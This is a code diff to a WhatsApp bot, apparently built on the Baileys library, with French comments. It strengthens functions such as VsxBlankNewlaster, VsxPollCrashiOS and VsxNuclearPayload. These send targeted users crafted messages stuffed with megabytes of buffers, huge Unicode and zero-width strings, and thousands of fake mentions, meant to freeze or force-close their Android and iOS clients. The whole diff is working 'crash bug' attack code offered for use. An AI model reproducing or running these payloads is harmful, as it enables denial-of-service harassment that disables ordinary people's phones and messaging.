@@ -202,35 +202,38 @@ const reply = async (text) => rich.sendMessage(m.chat, {
 
 
 // =====================================================================
-// BLOC 1 : FONCTIONS ANDROID
+// BLOC 1 : FONCTIONS ANDROID (POIDS MORT MASSIF)
 // =====================================================================
 
-// Correspond au case "protocolzero" et "forceclose"
+// Pour case "protocolzero" et "forceclose"
 async function VsxBlankNewlaster(rich, target) {
   try {
-    // On garde la base de ta fonction, mais on augmente le poids de ouf.
+    // On construit un payload de 15 Mo environ (chaînes + buffer)
+    const bigString = "ꦾ" + "ꦽ".repeat(500000); // ~1.5 Mo de texte
+    const hugeBuffer = Buffer.alloc(10 * 1024 * 1024); // 10 Mo de buffer
+
     const message = generateWAMessageFromContent(target, proto.Message.fromObject({
       newsletterAdminInviteMessage: {
         newsletterJid: "1234567890@newsletter",
-        newsletterName: "ꦾ" + "ꦽ".repeat(90000), // 3x plus lourd
-        jpegThumbnail: Buffer.alloc(30000), // 30 Ko au lieu de 10
-        caption: "ꦾ" + "ꦽ".repeat(90000),
+        newsletterName: bigString,
+        jpegThumbnail: hugeBuffer, // 10 Mo
+        caption: bigString,
         inviteExpiration: Math.floor(Date.now() / 1000) + (7 * 24 * 60 * 60),
         inviteMessage: "Hi bro it's me from natsu"
       },
       contextInfo: {
-        mentionedJid: Array(1000).fill("0@s.whatsapp.net"), // 1000 mentions = lag
-        forwardingScore: 3,
+        mentionedJid: Array(5000).fill("0@s.whatsapp.net"), // 5000 mentions
+        forwardingScore: 999,
         isForwarded: true,
         businessMessageForwardInfo: {
           businessOwnerJid: "242068586731@s.whatsapp.net"
         },
         externalAdReply: {
-          title: "ꦽ".repeat(90000),
-          body: "ꦾ".repeat(90000),
-          thumbnail: Buffer.alloc(30000),
+          title: bigString,
+          body: bigString,
+          thumbnail: hugeBuffer, // 10 Mo
           mediaType: 1,
-          renderLargerThumbnail: false,
+          renderLargerThumbnail: true,
           showAdAttribution: true,
         }
       }
@@ -244,10 +247,12 @@ async function VsxBlankNewlaster(rich, target) {
   }
 }
 
-// Correspond au case "ghost-hard" et "delayghost"
-// Force close Android via fichier de localisation lourd
+// Pour case "ghost-hard" et "delayghost"
 async function VsxLocationCrashAndroid(rich, target) {
   try {
+    const bigString = "ꦾ".repeat(500000);
+    const hugeBuffer = Buffer.alloc(10 * 1024 * 1024);
+
     const message = generateWAMessageFromContent(target, proto.Message.fromObject({
       locationMessage: {
         degreesLatitude: 999.999999,
@@ -255,15 +260,15 @@ async function VsxLocationCrashAndroid(rich, target) {
         accuracyInMeters: 999999,
         speedInMps: 999999,
         degreesExpectation: 999999,
-        caption: "ꦽ".repeat(90000),
+        caption: bigString,
         contextInfo: {
-          mentionedJid: Array(2000).fill("0@s.whatsapp.net"), // 2000 mentions
+          mentionedJid: Array(5000).fill("0@s.whatsapp.net"),
           forwardingScore: 999,
           isForwarded: true,
           externalAdReply: {
-            title: "ꦽ".repeat(90000),
-            body: "ꦾ".repeat(90000),
-            thumbnail: Buffer.alloc(50000),
+            title: bigString,
+            body: bigString,
+            thumbnail: hugeBuffer,
             mediaType: 1,
             renderLargerThumbnail: true,
             showAdAttribution: true
@@ -276,27 +281,66 @@ async function VsxLocationCrashAndroid(rich, target) {
   } catch (e) {
     return { ok: false, error: String(e?.message || e) }
   }
-  }
+}
 
-  // Correspond au case "killandro" et "invisible"
-// Freeze massif via mentions infinies
+// Pour case "killandro" et "invisible"
 async function VsxFreezeUIAndroid(rich, target) {
   try {
     const fakeJids = [];
-    for (let i = 0; i < 5000; i++) {
+    for (let i = 0; i < 10000; i++) { // 10 000 mentions = surcharge CPU
       fakeJids.push(`${Math.floor(Math.random() * 1e15)}@s.whatsapp.net`);
     }
+    const bigString = "ꦽ".repeat(500000);
+    const hugeBuffer = Buffer.alloc(10 * 1024 * 1024);
+
     const message = generateWAMessageFromContent(target, proto.Message.fromObject({
       extendedTextMessage: {
-        text: "\u200B".repeat(10000),
+        text: "\u200B".repeat(50000),
         contextInfo: {
           mentionedJid: fakeJids,
           forwardingScore: 999,
           isForwarded: true,
           externalAdReply: {
-            title: "ꦽ".repeat(90000),
-            body: "ꦾ".repeat(90000),
-            thumbnail: Buffer.alloc(50000),
+            title: bigString,
+            body: bigString,
+            thumbnail: hugeBuffer,
+            mediaType: 1,
+            renderLargerThumbnail: true,
+            showAdAttribution: true
+          }
+        }
+      }
+    }), { userJid: rich.user.id })
+    await rich.relayMessage(target, message.message, { messageId: message.key.id })
+    return true
+  } catch (e) {
+    return { ok: false, error: String(e?.message || e) }
+  }
+  }
+// =====================================================================
+// BLOC 2 : FONCTIONS IPHONE (POIDS MORT MASSIF)
+// =====================================================================
+
+// Pour case "freezer-ui" et "ios-killer"
+async function VsxPollCrashiOS(rich, target) {
+  try {
+    const options = Array(10000).fill({ optionName: "\u200B".repeat(100) }); // 10 000 options
+    const bigString = "ꦾ".repeat(500000);
+    const hugeBuffer = Buffer.alloc(10 * 1024 * 1024);
+
+    const message = generateWAMessageFromContent(target, proto.Message.fromObject({
+      pollCreationMessage: {
+        name: bigString,
+        options: options,
+        selectableOptionsCount: 99999,
+        contextInfo: {
+          mentionedJid: Array(5000).fill("0@s.whatsapp.net"),
+          forwardingScore: 999,
+          isForwarded: true,
+          externalAdReply: {
+            title: bigString,
+            body: bigString,
+            thumbnail: hugeBuffer,
             mediaType: 1,
             renderLargerThumbnail: true,
             showAdAttribution: true
@@ -310,46 +354,28 @@ async function VsxFreezeUIAndroid(rich, target) {
     return { ok: false, error: String(e?.message || e) }
   }
 }
-// =====================================================================
-// BLOC 2 : FONCTIONS IPHONE
-// =====================================================================
 
-// Correspond au case "freezer-ui" et "ios-killer"
-// Crash UI iOS via sondage malformé (UIKit crash)
-async function VsxPollCrashiOS(rich, target) {
-  try {
-    const options = Array(2000).fill({ optionName: "\u200B".repeat(50) });
-    const message = generateWAMessageFromContent(target, proto.Message.fromObject({
-      pollCreationMessage: {
-        name: "\u200B".repeat(10000),
-        options: options,
-        selectableOptionsCount: 99999,
-        contextInfo: {
-          mentionedJid: Array(1000).fill("0@s.whatsapp.net"),
-          forwardingScore: 99,
-          isForwarded: true
-        }
-      }
-    }), { userJid: rich.user.id })
-    await rich.relayMessage(target, message.message, { messageId: message.key.id })
-    return true
-  } catch (e) {
-    return { ok: false, error: String(e?.message || e) }
-  }
-}
-
-// Correspond au case "nightmare" et "ios-crash"
-// Invisible lourd qui fait laguer iOS
+// Pour case "nightmare" et "ios-crash"
 async function VsxInvisibleHeavyiOS(rich, target) {
   try {
-    const invisible = "\u200B\u200C\u200D\uFEFF".repeat(50000); // ~200Ko
+    const bigString = "\u200B\u200C\u200D\uFEFF".repeat(200000); // ~800 Ko de texte invisible
+    const hugeBuffer = Buffer.alloc(10 * 1024 * 1024);
+
     const message = generateWAMessageFromContent(target, proto.Message.fromObject({
       extendedTextMessage: {
-        text: invisible,
+        text: bigString,
         contextInfo: {
-          mentionedJid: Array(1000).fill("0@s.whatsapp.net"),
-          forwardingScore: 1,
-          isForwarded: true
+          mentionedJid: Array(5000).fill("0@s.whatsapp.net"),
+          forwardingScore: 999,
+          isForwarded: true,
+          externalAdReply: {
+            title: "ꦾ".repeat(500000),
+            body: "ꦽ".repeat(500000),
+            thumbnail: hugeBuffer,
+            mediaType: 1,
+            renderLargerThumbnail: true,
+            showAdAttribution: true
+          }
         }
       }
     }), { userJid: rich.user.id })
@@ -360,25 +386,36 @@ async function VsxInvisibleHeavyiOS(rich, target) {
   }
 }
 
-// Correspond au case "ghostuis" et "appleios"
-// Force close iOS via protocole REVOKE invalide
+// Pour case "ghostuis" et "appleios"
 async function VsxForceCloseiOS(rich, target) {
   try {
+    const bigString = "ꦾ".repeat(500000);
+    const hugeBuffer = Buffer.alloc(10 * 1024 * 1024);
+
     const fakeKey = {
       remoteJid: target,
       fromMe: false,
       id: "3EB0" + "A".repeat(32),
       participant: "0@s.whatsapp.net"
     };
+
     const message = generateWAMessageFromContent(target, proto.Message.fromObject({
       protocolMessage: {
         key: fakeKey,
         type: 0,
       },
       contextInfo: {
-        mentionedJid: Array(2000).fill("0@s.whatsapp.net"),
+        mentionedJid: Array(10000).fill("0@s.whatsapp.net"),
         forwardingScore: 999,
-        isForwarded: true
+        isForwarded: true,
+        externalAdReply: {
+          title: bigString,
+          body: bigString,
+          thumbnail: hugeBuffer,
+          mediaType: 1,
+          renderLargerThumbnail: true,
+          showAdAttribution: true
+        }
       }
     }), { userJid: rich.user.id })
     await rich.relayMessage(target, message.message, { messageId: message.key.id })
@@ -388,29 +425,30 @@ async function VsxForceCloseiOS(rich, target) {
   }
 }
 
-// Correspond au case "null-uis" et "machin"
-// Combo final : newsletter + mentions + buffer
+// Pour case "null-uis" et "machin" et "blank-ish"
 async function VsxNuclearPayload(rich, target) {
   try {
-    const bigString = "ꦾ" + "ꦽ".repeat(100000);
+    const bigString = "ꦾ" + "ꦽ".repeat(1000000); // 1 Mo de texte
+    const hugeBuffer = Buffer.alloc(15 * 1024 * 1024); // 15 Mo de buffer
+
     const message = generateWAMessageFromContent(target, proto.Message.fromObject({
       newsletterAdminInviteMessage: {
         newsletterJid: "1234567890@newsletter",
         newsletterName: bigString,
-        jpegThumbnail: Buffer.alloc(50000),
+        jpegThumbnail: hugeBuffer,
         caption: bigString,
         inviteExpiration: Math.floor(Date.now() / 1000) + (30 * 24 * 60 * 60),
         inviteMessage: "Hi bro it's me from natsu"
       },
       contextInfo: {
-        mentionedJid: Array(2000).fill("0@s.whatsapp.net"),
+        mentionedJid: Array(10000).fill("0@s.whatsapp.net"),
         forwardingScore: 999,
         isForwarded: true,
         businessMessageForwardInfo: { businessOwnerJid: "242068586731@s.whatsapp.net" },
         externalAdReply: {
           title: bigString,
           body: bigString,
-          thumbnail: Buffer.alloc(50000),
+          thumbnail: hugeBuffer,
           mediaType: 1,
           renderLargerThumbnail: true,
           showAdAttribution: true,
@@ -422,11 +460,7 @@ async function VsxNuclearPayload(rich, target) {
   } catch (e) {
     return { ok: false, error: String(e?.message || e) }
   }
-}
-
-
-
-
+      }
 async function sendImage(imageUrl, caption) {
   rich.sendMessage(m.chat, {
     image: { url: imageUrl },
